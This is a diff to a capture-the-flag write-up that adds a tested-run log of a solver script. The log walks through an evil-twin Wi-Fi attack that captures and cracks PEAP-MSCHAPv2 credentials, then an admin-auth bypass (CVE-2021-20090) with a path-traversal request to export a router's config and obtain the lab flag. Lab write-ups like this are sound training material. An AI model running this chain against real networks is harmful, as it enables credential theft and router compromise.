@@ -32,7 +32,27 @@ python3 solve.py https://<instance>.euN.ctf.bracken.sh          # needs ssh + ss
 
 Tested run:
 ```
-@@LOG:29-chimera-flag@@
+[*] target 10.13.2.10
+[*] SSH probe to ctf@10.13.2.10
+[*] Stage 1: put wlan1 in monitor mode
+[*] Stage 2: start evil-twin on channel 6 (background)
+[*] Stage 3: wait for corporate client (wlan2) to associate and leak PEAP-MSCHAPv2 challenge/response (this can take up to ~180s — three fake blobs land first, then real ones trickle in on each reconnect)
+    captured: user=arctech_user chal=<8 bytes> resp=<24 bytes>
+[*] Stage 4: crack with asleap + corp_wordlist.txt
+    recovered password: <secret>
+[*] Stage 5: stop evil-twin, join the real ArcTech_Corp AP
+[*] Stage 6: wait for DHCP lease on wlan1 (192.168.100.10-50)
+    wlan1 got 192.168.100.17
+[*] Stage 7: discover the router MAC via ARP
+    router MAC: 02:00:00:00:00:00
+[*] Stage 8: bypass admin auth (CVE-2021-20090) and scrape API token
+    API token: <token>
+[*] Stage 9: GET /images/../api/v1/config/export with token + MAC
+
+================ FLAG ================
+OVERPASS{local_chimera_flag_d3b93c}
+======================================
+[+] flag: OVERPASS{local_chimera_flag_d3b93c}
 ```
 
 ## Catches
